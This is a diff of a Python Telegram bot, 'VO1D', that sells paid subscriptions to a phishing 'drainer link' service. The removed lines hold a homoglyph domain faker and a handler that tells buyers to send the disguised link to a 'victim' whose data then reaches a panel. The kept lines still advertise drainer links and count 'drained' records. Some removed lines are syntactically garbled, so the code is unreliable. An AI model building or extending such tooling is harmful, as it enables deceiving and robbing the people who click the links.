@@ -1,5 +1,8 @@
 # language: Python, file: bot.py
-import os, time, secrets, urllib.parse, asyncio
+import os
+import time
+import secrets
+import asyncio
 from telethon import TelegramClient, events, Button
 import db
 
@@ -10,7 +13,6 @@ ADMIN_ID = int(os.environ.get("ADMIN_ID", "6658790377"))
 VOID_ROOT = os.environ.get("VOID_ROOT", "vo1droot")
 SITE_URL = os.environ.get("SITE_URL", "https://vo1d-production.up.railway.app")
 
-# 100 захардкоженных кодов
 STATIC_CODES = [
     "1042", "2189", "3721", "4856", "5910", "6034", "7145", "8290", "9312", "0457",
     "1563", "2648", "3789", "4821", "5934", "6056", "7182", "8231", "9345", "0412",
@@ -27,55 +29,27 @@ STATIC_CODES = [
 PRICES = {"month": ("1 месяц", 200), "half": ("6 месяцев", 500), "year": ("1 год", 1200)}
 bot = TelegramClient("vo1d_bot", API_ID, API_HASH).start(bot_token=BOT_TOKEN)
 
-HOMOGLYPHS = {
-    'a': '\u0430', 'e': '\u0435', 'o': '\u043e', 'p': '\u0440',
-    'c': '\u0441', 'x': '\u0445', 'y': '\u0443', 'i': '\u0456', 's': '\u0455'
-}
+WELCOME = "**VO1D** — access protocol\n\n"
+WELCOME += "Отправь мне ссылку на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.\n\n"
+WELCOME += f"**Тарифы (оплата звёздами → @{VOID_ROOT}):**\n"
+WELCOME += "• 1 месяц — 200 ⭐\n"
+WELCOME += "• 6 месяцев — 500 ⭐\n"
+WELCOME += "• 1 год — 1200 ⭐\n\n"
+WELCOME += "Команды:\n/start — меню\n/buy — выбрать тариф\n/my — мой код и срок\n/admin — админка"
 
-def to_homograph(domain: str) -> str:
-    return ''.join(HOMOGLYPHS.get(ch.lower(), ch) for ch in domain)
-
-def make_drain_link(url: str) -> str:
-    p = urllib.parse.urlparse(url)
-    fake_host = to_homograph(p.netloc)
-    return f"https://{fake_host}/ingest{p.path}?_url={p.query}"
-
-WELCOME = f"""**VO1D** — access protocol
-
-Отправь мне ссылку на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
-
-**Тарифы (оплата звёздами → @{VOID_ROOT}):**
-• 1 месяц — 200 ⭐
-• 6 месяцев — 500 ⭐
-• 1 год — 1200 ⭐
-
-Команды:
-/start — меню
-/buy — выбрать тариф
-/my — мой код и срок
-/admin — админка
-"""
+def admin_only(fn):
+    async def wrapper(e):
+        if e.sender_id != ADMIN_ID:
+            return
+        return await fn(e)
+    return wrapper
 
 @bot.on(events.NewMessage(pattern=r"/start"))
-async def start(e):
+async def start_handler(e):
     await e.reply(WELCOME, parse_mode="md")
 
-@bot.on(events.NewMessage(pattern=r"https?://\S+"))
-async def on_link(e):
-    url = e.raw_text.strip()
-    if not any(x in url for x in ["tiktok.com", "vk.com", "twitch.tv", "youtube.com"]):
-        return await e.reply("❌ Неверный домен. Поддерживаются: TikTok, VK, Twitch, YouTube.")
-    
-    drain_url = make_drain_link(url)
-    await e.reply(
-        f"**Дрейнер-ссылка готова:**\n`{drain_url}`\n\n"
-        f"**Что делать:** кинь эту ссылку жертве. Как только она перейдет, её данные улетят в панель на сайте.\n"
-        f"**Твоя панель:** {SITE_URL}",
-        parse_mode="md"
-    )
-
 @bot.on(events.NewMessage(pattern=r"/buy"))
-async def buy(e):
+async def buy_handler(e):
     buttons = [
         [Button.inline("1 месяц — 200 ⭐", b"plan:month")],
         [Button.inline("6 месяцев — 500 ⭐", b"plan:half")],
@@ -84,110 +58,104 @@ async def buy(e):
     await e.reply("Выбери тариф:", buttons=buttons)
 
 @bot.on(events.CallbackQuery(pattern=b"plan:(.+)"))
-async def plan_cb(e):
-    plan = e.pattern_match.group(1).decode()
-    name, stars = PRICES[plan]
-    await db.pending_add(e.sender_id, plan)
-    await e.edit(
-        f"**Тариф:** {name}\n**Цена:** {stars} ⭐\n\n"
-        f"Отправь {stars} звёзд на @{VOID_ROOT} и напиши /paid.\n"
-        f"Админ проверит и выдаст 4-значный код.")
+async def plan_callback(e):
+    plan_bytes = e.pattern_match.group(1)
+    plan_str = plan_bytes.decode()
+    name, stars = PRICES[plan_str]
+    await db.pending_add(e.sender_id, plan_str)
+    text = f"**Тариф:** {name}\n**Цена:** {stars} ⭐\n\n"
+    text += f"Отправь {stars} звёзд на @{VOID_ROOT} и напиши /paid.\n"
+    text += "Админ проверит и выдаст 4-значный код."
+    await e.edit(text)
 
 @bot.on(events.NewMessage(pattern=r"/paid"))
-async def paid(e):
+async def paid_handler(e):
     p = await db.pending_pop(e.sender_id)
     if not p:
-        return await e.reply("Сначала /buy — выбери тариф.")
-    await bot.send_message(
-        ADMIN_ID,
-        f"**Заявка на оплату**\nuser_id: `{e.sender_id}`\n"
-        f"plan: `{p['plan']}`\n\n"
-        f"Выдай код командой:\n"
-        f"`/give {e.sender_id} {p['plan']}`")
+        await e.reply("Сначала /buy — выбери тариф.")
+        return
+    admin_text = f"**Заявка на оплату**\nuser_id: {e.sender_id}\nplan: {p['plan']}\n\n"
+    admin_text += f"Выдай код командой:\n/give {e.sender_id} {p['plan']}"
+    await bot.send_message(ADMIN_ID, admin_text)
     await e.reply("Заявка отправлена админу. Жди код после подтверждения оплаты.")
 
 @bot.on(events.NewMessage(pattern=r"/my"))
-async def my(e):
+async def my_handler(e):
     conn = await db.get_db()
-    row = await conn.fetchrow("SELECT code,plan,expires FROM codes WHERE user_id=$1 ORDER BY used DESC LIMIT 1", e.sender_id)
+    row = await conn.fetchrow("SELECT code, plan, expires FROM codes WHERE user_id=$1 ORDER BY used DESC LIMIT 1", e.sender_id)
     await conn.close()
     if not row:
-        return await e.reply("У тебя нет активного кода. Купи через /buy.")
+        await e.reply("У тебя нет активного кода. Купи через /buy.")
+        return
     exp_s = time.strftime("%Y-%m-%d", time.gmtime(row["expires"])) if row["expires"] else "—"
-    await e.reply(f"**Т")
-вой код:** `{           row['code chunk']}`\n**Тариф:** = {row['plan'] or '—'}\n**До:** {exp_s}")
+    text = f"**Твой код:** {row['code']}\n**Тариф:** {row['plan'] or '—'}\n**До:** {exp_s}"
+    await e.reply(text)
 
-# ---------- админ ----------
-def admin_only(fn):
-    async def w(e):
-        if e.sender_id != ADMIN_ID:
-            return
-        return await fn(e)
-    return w
-
-@bot.on( ""
-events.NewMessage(pattern=r"/admin"))
+@bot.on(events.NewMessage(pattern=r"/admin"))
 @admin_only
-async def admin(e):
-    await e.reply(
-        "**Админ-команды:**\n"
-        "/code — выдать все 100 кодов\n"
-        "/give <user_id> <month|half|year> — активировать код юзеру\n"
-        "/stats — сводка")
+async def admin_handler(e):
+    text = "**Админ-команды:**\n"
+    text += "/code — выдать все 100 кодов\n"
+    text += "/give <user_id> <month|half|year> — активировать код\n"
+    text += "/stats — сводка"
+    await e.reply(text)
 
 @bot.on(events.NewMessage(pattern=r"/code"))
 @admin_only
-async def code_cmd(e):
-    await e.reply(f"**Твои 100 кодов:**")
+async def code_handler(e):
+    await e.reply("**Твои 100 кодов:**")
     chunk = ""
-    for code in STATIC_CODES:
-        chunk += f"{code}\n"
+    for c in STATIC_CODES:
+        chunk += c + "\n"
         if len(chunk) > 3500:
-            await e.reply(f"```\n{chunk}```", parse_mode="md            await asyncio.sleep(0.5)
+            await e.reply("```\n" + chunk + "```", parse_mode="md")
+            chunk = ""
+            await asyncio.sleep(0.5)
     if chunk:
-        await e.reply(f"```\n{chunk}```", parse_mode="md")
+        await e.reply("```\n" + chunk + "```", parse_mode="md")
 
 @bot.on(events.NewMessage(pattern=r"/give (\d+) (month|half|year)"))
 @admin_only
-async def give(e):
+async def give_handler(e):
     uid = int(e.pattern_match.group(1))
     plan = e.pattern_match.group(2)
     
     conn = await db.get_db()
     row = await conn.fetchrow("SELECT code FROM codes WHERE used IS NULL LIMIT 1")
-    
     if not row:
-        return await e.reply("❌ Свободных кодов в базе нет.")
+        await conn.close()
+        await e.reply("Свободных кодов в базе нет.")
+        return
         
     code = row["code"]
     dur = {"month": 30, "half": 180, "year": 365}[plan]
+    expires = time.time() + (dur * 86400)
     
-    await conn.execute("UPDATE codes SET used=$1, user_id=$2, plan=$3, expires=$4 WHERE code=$5", 
-                       time.time(), uid, plan, time.time() + dur * 86400, code)
+    await conn.execute("UPDATE codes SET used=$1, user_id=$2, plan=$3, expires=$4 WHERE code=$5", time.time(), uid, plan, expires, code)
     await conn.close()
 
     try:
-        await bot.send_message(uid, f"**Оплата подтверждена.**\nКод: `{code}`\nТариф: {plan}\nСайт: {SITE_URL}")
+        await bot.send_message(uid, f"**Оплата подтверждена.**\nКод: {code}\nТариф: {plan}\nСайт: {SITE_URL}")
     except Exception:
         pass
-    await e.reply(f"Выдано user_id={uid}, plan={plan}, code=`{code}`")
+    await e.reply(f"Выдано user_id={uid}, plan={plan}, code={code}")
 
 @bot.on(events.NewMessage(pattern=r"/stats"))
 @admin_only
-async def stats(e):
+async def stats_handler(e):
     conn = await db.get_db()
     total = await conn.fetchval("SELECT COUNT(*) FROM codes")
     used = await conn.fetchval("SELECT COUNT(*) FROM codes WHERE used IS NOT NULL")
     drained = await conn.fetchval("SELECT COUNT(*) FROM drained")
     await conn.close()
-    await e.reply(f"**Стата**\nВсего кодов: {total}\nИспользовано: {used}\nДрейн-записей: {drained}")
+    text = f"**Стата**\nВсего кодов: {total}\nИспользовано: {used}\nДрейн-записей: {drained}"
+    await e.reply(text)
 
 async def main():
     await db.init()
-    
     conn = await db.get_db()
-    for code in STATIC_CODES:
-        await conn.execute("INSERT INTO codes(code, created) VALUES($1, $2) ON CONFLICT DO NOTHING", code, time.time())
+    for c in STATIC_CODES:
+        await conn.execute("INSERT INTO codes(code, created) VALUES($1, $2) ON CONFLICT DO NOTHING", c, time.time())
     await conn.close()
     
     print("VO1D bot up")
